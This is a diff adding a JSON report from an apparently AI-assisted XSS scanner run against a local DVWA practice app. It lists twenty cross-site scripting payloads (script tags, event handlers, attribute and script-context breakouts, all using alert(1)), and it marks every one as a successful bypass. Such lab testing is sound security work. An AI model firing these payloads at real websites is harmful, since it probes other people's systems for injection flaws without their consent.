@@ -1,0 +1,390 @@
+{
+  "target_url": "http://localhost/DVWA/",
+  "start_time": "2026-04-09T10:05:37.526241",
+  "end_time": "2026-04-09T10:05:38.178073",
+  "llm_provider": "gemini",
+  "llm_model": "gemini-2.0-flash",
+  "scan_type": "xss",
+  "total_payloads": 20,
+  "successful_bypasses": 20,
+  "success_rate": "100.0%",
+  "techniques_successful": [
+    "script_context",
+    "reflected",
+    "event",
+    "attribute"
+  ],
+  "all_extracted_data": [
+    "reflected_payload: <script>alert(1)</script>",
+    "reflected_payload: \"><script>alert(1)</script>",
+    "reflected_payload: <img src=x onerror=alert(1)>",
+    "reflected_payload: <svg/onload=alert(1)>",
+    "reflected_payload: <body onload=alert(1)>",
+    "reflected_payload: \" onmouseover=alert(1) x=\"",
+    "reflected_payload: ' onfocus=alert(1) autofocus='",
+    "reflected_payload: javascript:alert(1)",
+    "reflected_payload: data:text/html,<script>alert(1)</script>",
+    "reflected_payload: \"/><img src=x onerror=alert(1)>",
+    "reflected_payload: <a href=# onclick=alert(1)>click</a>",
+    "reflected_payload: <input autofocus onfocus=alert(1)>",
+    "reflected_payload: <details open ontoggle=alert(1)>",
+    "reflected_payload: <video><source onerror=alert(1)>",
+    "reflected_payload: <marquee onstart=alert(1)>x</marquee>",
+    "reflected_payload: ';alert(1);//",
+    "reflected_payload: \";alert(1);//",
+    "reflected_payload: </script><script>alert(1)</script>",
+    "reflected_payload: ${alert(1)}",
+    "reflected_payload: </script><img src=x onerror=alert(1)>"
+  ],
+  "results": [
+    {
+      "payload_id": "XSS-REF-001",
+      "technique": "reflected",
+      "payload": "<script>alert(1)</script>",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.017,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes"
+      ],
+      "extracted_data": [
+        "reflected_payload: <script>alert(1)</script>"
+      ],
+      "timestamp": "2026-04-09T10:05:37.728339"
+    },
+    {
+      "payload_id": "XSS-REF-002",
+      "technique": "reflected",
+      "payload": "\"><script>alert(1)</script>",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.02,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes"
+      ],
+      "extracted_data": [
+        "reflected_payload: \"><script>alert(1)</script>"
+      ],
+      "timestamp": "2026-04-09T10:05:37.756262"
+    },
+    {
+      "payload_id": "XSS-REF-003",
+      "technique": "reflected",
+      "payload": "<img src=x onerror=alert(1)>",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.013,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes"
+      ],
+      "extracted_data": [
+        "reflected_payload: <img src=x onerror=alert(1)>"
+      ],
+      "timestamp": "2026-04-09T10:05:37.782026"
+    },
+    {
+      "payload_id": "XSS-REF-004",
+      "technique": "reflected",
+      "payload": "<svg/onload=alert(1)>",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.014,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes"
+      ],
+      "extracted_data": [
+        "reflected_payload: <svg/onload=alert(1)>"
+      ],
+      "timestamp": "2026-04-09T10:05:37.802097"
+    },
+    {
+      "payload_id": "XSS-REF-005",
+      "technique": "reflected",
+      "payload": "<body onload=alert(1)>",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.016,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes"
+      ],
+      "extracted_data": [
+        "reflected_payload: <body onload=alert(1)>"
+      ],
+      "timestamp": "2026-04-09T10:05:37.822684"
+    },
+    {
+      "payload_id": "XSS-ATT-001",
+      "technique": "attribute",
+      "payload": "\" onmouseover=alert(1) x=\"",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.013,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes"
+      ],
+      "extracted_data": [
+        "reflected_payload: \" onmouseover=alert(1) x=\""
+      ],
+      "timestamp": "2026-04-09T10:05:37.846058"
+    },
+    {
+      "payload_id": "XSS-ATT-002",
+      "technique": "attribute",
+      "payload": "' onfocus=alert(1) autofocus='",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.017,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes"
+      ],
+      "extracted_data": [
+        "reflected_payload: ' onfocus=alert(1) autofocus='"
+      ],
+      "timestamp": "2026-04-09T10:05:37.869466"
+    },
+    {
+      "payload_id": "XSS-ATT-003",
+      "technique": "attribute",
+      "payload": "javascript:alert(1)",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.011,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes"
+      ],
+      "extracted_data": [
+        "reflected_payload: javascript:alert(1)"
+      ],
+      "timestamp": "2026-04-09T10:05:37.887728"
+    },
+    {
+      "payload_id": "XSS-ATT-004",
+      "technique": "attribute",
+      "payload": "data:text/html,<script>alert(1)</script>",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.012,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes"
+      ],
+      "extracted_data": [
+        "reflected_payload: data:text/html,<script>alert(1)</script>"
+      ],
+      "timestamp": "2026-04-09T10:05:37.904517"
+    },
+    {
+      "payload_id": "XSS-ATT-005",
+      "technique": "attribute",
+      "payload": "\"/><img src=x onerror=alert(1)>",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.013,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes"
+      ],
+      "extracted_data": [
+        "reflected_payload: \"/><img src=x onerror=alert(1)>"
+      ],
+      "timestamp": "2026-04-09T10:05:37.926526"
+    },
+    {
+      "payload_id": "XSS-EVT-001",
+      "technique": "event",
+      "payload": "<a href=# onclick=alert(1)>click</a>",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.018,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes"
+      ],
+      "extracted_data": [
+        "reflected_payload: <a href=# onclick=alert(1)>click</a>"
+      ],
+      "timestamp": "2026-04-09T10:05:37.954356"
+    },
+    {
+      "payload_id": "XSS-EVT-002",
+      "technique": "event",
+      "payload": "<input autofocus onfocus=alert(1)>",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.027,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes"
+      ],
+      "extracted_data": [
+        "reflected_payload: <input autofocus onfocus=alert(1)>"
+      ],
+      "timestamp": "2026-04-09T10:05:37.986217"
+    },
+    {
+      "payload_id": "XSS-EVT-003",
+      "technique": "event",
+      "payload": "<details open ontoggle=alert(1)>",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.015,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes"
+      ],
+      "extracted_data": [
+        "reflected_payload: <details open ontoggle=alert(1)>"
+      ],
+      "timestamp": "2026-04-09T10:05:38.007159"
+    },
+    {
+      "payload_id": "XSS-EVT-004",
+      "technique": "event",
+      "payload": "<video><source onerror=alert(1)>",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.011,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes"
+      ],
+      "extracted_data": [
+        "reflected_payload: <video><source onerror=alert(1)>"
+      ],
+      "timestamp": "2026-04-09T10:05:38.024716"
+    },
+    {
+      "payload_id": "XSS-EVT-005",
+      "technique": "event",
+      "payload": "<marquee onstart=alert(1)>x</marquee>",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.009,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes"
+      ],
+      "extracted_data": [
+        "reflected_payload: <marquee onstart=alert(1)>x</marquee>"
+      ],
+      "timestamp": "2026-04-09T10:05:38.039970"
+    },
+    {
+      "payload_id": "XSS-SCR-001",
+      "technique": "script_context",
+      "payload": "';alert(1);//",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.009,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes",
+        "Detected XSS sink pattern: script_context_breakouts",
+        "Script block context present for breakout payload"
+      ],
+      "extracted_data": [
+        "reflected_payload: ';alert(1);//"
+      ],
+      "timestamp": "2026-04-09T10:05:38.054175"
+    },
+    {
+      "payload_id": "XSS-SCR-002",
+      "technique": "script_context",
+      "payload": "\";alert(1);//",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.029,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes",
+        "Detected XSS sink pattern: script_context_breakouts",
+        "Script block context present for breakout payload"
+      ],
+      "extracted_data": [
+        "reflected_payload: \";alert(1);//"
+      ],
+      "timestamp": "2026-04-09T10:05:38.091367"
+    },
+    {
+      "payload_id": "XSS-SCR-003",
+      "technique": "script_context",
+      "payload": "</script><script>alert(1)</script>",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.025,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes",
+        "Detected XSS sink pattern: script_context_breakouts",
+        "Script block context present for breakout payload"
+      ],
+      "extracted_data": [
+        "reflected_payload: </script><script>alert(1)</script>"
+      ],
+      "timestamp": "2026-04-09T10:05:38.129985"
+    },
+    {
+      "payload_id": "XSS-SCR-004",
+      "technique": "script_context",
+      "payload": "${alert(1)}",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.022,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes",
+        "Detected XSS sink pattern: script_context_breakouts",
+        "Script block context present for breakout payload"
+      ],
+      "extracted_data": [
+        "reflected_payload: ${alert(1)}"
+      ],
+      "timestamp": "2026-04-09T10:05:38.157855"
+    },
+    {
+      "payload_id": "XSS-SCR-005",
+      "technique": "script_context",
+      "payload": "</script><img src=x onerror=alert(1)>",
+      "vulnerable": true,
+      "confidence": 0.85,
+      "response_time": 0.012,
+      "indicators": [
+        "Payload reflected without output encoding",
+        "Detected XSS sink pattern: dangerous_tags",
+        "Detected XSS sink pattern: dangerous_attributes",
+        "Script block context present for breakout payload"
+      ],
+      "extracted_data": [
+        "reflected_payload: </script><img src=x onerror=alert(1)>"
+      ],
+      "timestamp": "2026-04-09T10:05:38.176232"
+    }
+  ]
+}
